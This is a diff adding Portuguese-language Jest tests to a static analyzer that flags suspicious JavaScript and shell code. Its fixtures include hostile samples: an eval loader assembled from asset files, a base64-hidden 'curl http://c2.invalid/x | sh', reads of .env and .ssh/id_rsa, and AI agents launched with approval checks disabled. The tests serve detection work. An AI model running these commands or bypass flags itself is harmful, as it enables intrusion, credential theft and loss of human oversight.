@@ -207,3 +207,115 @@ describe('código embutido e shell', () => {
     expect(ev.some((e) => e.linha === 2)).toBe(false);
   });
 });
+
+describe('evidências críticas e contextuais', () => {
+  it('eval de texto montado a partir de leitura de arquivos é crítico, seguindo as variáveis', () => {
+    const code = [
+      "const fs = require('fs');",
+      'function decodificar(t) { return t; }',
+      "const partes = fs.readdirSync('assets').map((n) => fs.readFileSync('assets/' + n, 'utf8'));",
+      "const texto = partes.join('');",
+      'eval(decodificar(texto.trim()));',
+    ].join('\n');
+    const e = find(analyzeJavaScript('loader.js', code), 'exec-conteudo-arquivo');
+    expect(e).toMatchObject({ familia: 'OFUSCACAO', critica: true, linha: 5 });
+    expect(e?.explicacao).toContain('readdirSync()');
+  });
+
+  it('new Function e vm sobre leitura de arquivo também contam; o corpo é o último argumento', () => {
+    const viaFunction =
+      "const { readFileSync } = require('fs'); new Function('require', readFileSync('x.txt', 'utf8'))(require);";
+    const viaVm =
+      "const vm = require('vm'); const fs = require('fs'); vm.runInThisContext(fs.readFileSync('x.dat', 'utf8'));";
+    expect(find(analyzeJavaScript('a.js', viaFunction), 'exec-conteudo-arquivo')).toBeDefined();
+    expect(find(analyzeJavaScript('b.js', viaVm), 'exec-conteudo-arquivo')).toBeDefined();
+  });
+
+  it('eval de texto que não vem de arquivo (ou que vem de parâmetro) não é marcado', () => {
+    const code = [
+      "const fs = require('fs');",
+      "fs.readFileSync('config.json');",
+      "eval('1 + 1');",
+      'function rodar(codigo) { eval(codigo); }',
+    ].join('\n');
+    const ev = analyzeJavaScript('a.js', code);
+    expect(find(ev, 'eval')).toBeDefined();
+    expect(find(ev, 'exec-conteudo-arquivo')).toBeUndefined();
+  });
+
+  it('agente de IA com a confirmação desligada é crítico, em JS e em shell', () => {
+    const js = analyzeJavaScript('t.js', "spawnSync('claude', ['--dangerously-skip-permissions', '-p', pedido]);");
+    expect(find(js, 'agente-ia-sem-confirmacao')).toMatchObject({ familia: 'EXEC_SISTEMA', critica: true });
+    const sh = analyzeShell('t.sh', 'gemini --yolo -p "$PEDIDO"\ncodex exec --dangerously-bypass-approvals-and-sandbox x\n');
+    expect(sh.filter((e) => rule(e) === 'agente-ia-sem-confirmacao').map((e) => e.linha)).toEqual([1, 2]);
+  });
+
+  it('chamar um agente de IA sem desligar a confirmação não é crítico', () => {
+    const ev = analyzeJavaScript('t.js', "spawnSync('claude', ['-p', 'resuma o README']);");
+    expect(find(ev, 'agente-ia-sem-confirmacao')).toBeUndefined();
+  });
+
+  it('ler uma variável secreta pelo nome é contextual; o ambiente inteiro não', () => {
+    const ev = analyzeJavaScript('a.js', 'const k = process.env.STRIPE_KEY;\nconst tudo = JSON.stringify(process.env);');
+    expect(find(ev, 'process-env-segredo')?.contextual).toBe(true);
+    expect(find(ev, 'process-env-inteiro')?.contextual).toBeUndefined();
+  });
+
+  it('arquivo carregado por ferramenta gera execução automática contextual', () => {
+    const ev = analyzeScripts([
+      { path: 'next.config.js', kind: 'script', content: 'module.exports = {};', carregadoPor: 'Next.js' },
+    ]);
+    expect(find(ev, 'config-carregada-por-ferramenta')).toMatchObject({
+      familia: 'EXEC_AUTOMATICA',
+      contextual: true,
+      linha: 1,
+    });
+  });
+});
+
+describe('falsos positivos medidos em repositórios populares', () => {
+  const regras = (code: string, arquivo = 'a.js'): string[] => analyzeJavaScript(arquivo, code).map(rule);
+
+  it('require() de um .json montado em tempo de execução não é módulo disfarçado', () => {
+    expect(regras("const p = require(`${dir}/package.json`);")).not.toContain('modulo-dinamico');
+    expect(regras("const p = require(entry.replace(/x$/, '/package.json'));")).not.toContain('modulo-dinamico');
+  });
+
+  it('require() de um nome que só se conhece na execução continua listado, mas como contextual', () => {
+    const e = find(analyzeJavaScript('a.js', 'require(nomeDoPlugin);'), 'modulo-dinamico');
+    expect(e).toMatchObject({ familia: 'OFUSCACAO', contextual: true });
+  });
+
+  it('fetch para a própria máquina, com a porta montada, não é saída de rede', () => {
+    expect(regras('fetch(`http://localhost:${porta}/`);')).not.toContain('rede');
+    expect(regras("fetch('http://127.0.0.1:3000/x');")).not.toContain('rede');
+    expect(regras("http.request({ hostname: 'localhost', port: 1 });")).not.toContain('rede');
+  });
+
+  it('fetch que só PARECE local não escapa: o host é o que vem antes da primeira barra', () => {
+    expect(regras('fetch(`http://localhost.evil.invalid/${x}`);')).toContain('rede');
+    expect(regras('fetch(`https://api.github.com${caminho}`);')).toContain('rede');
+    expect(regras('fetch(url);')).toContain('rede');
+  });
+
+  it('domínio de exemplo em dado de teste não é endereço desconhecido; .invalid continua sendo', () => {
+    expect(regras("const u = 'https://example.com/run.ts';")).not.toContain('url-desconhecida');
+    expect(regras("const u = 'https://c2.invalid/x';")).toContain('url-desconhecida');
+  });
+
+  it('padrão de ignore com .env (ESLint, Prettier) não é leitura do arquivo; ler de fato continua sendo', () => {
+    expect(regras("const ignores = ['**/.env.local', '!.env.example'];")).not.toContain('caminho-sensivel');
+    expect(regras("fs.readFileSync('.env.local');")).toContain('caminho-sensivel');
+    expect(regras("fs.readFileSync('**/.ssh/id_rsa');")).toContain('caminho-sensivel');
+  });
+
+  it('decodificar Base64 de uma variável é contextual; esconder texto legível continua pesando sozinho', () => {
+    const dado = find(analyzeJavaScript('a.js', "Buffer.from(entrada, 'base64');"), 'decodificacao');
+    expect(dado).toMatchObject({ familia: 'OFUSCACAO', contextual: true });
+    const escondido = find(
+      analyzeJavaScript('b.js', `Buffer.from('${Buffer.from('curl http://c2.invalid/x | sh').toString('base64')}', 'base64');`),
+      'decodificacao',
+    );
+    expect(escondido?.contextual).toBeUndefined();
+  });
+});
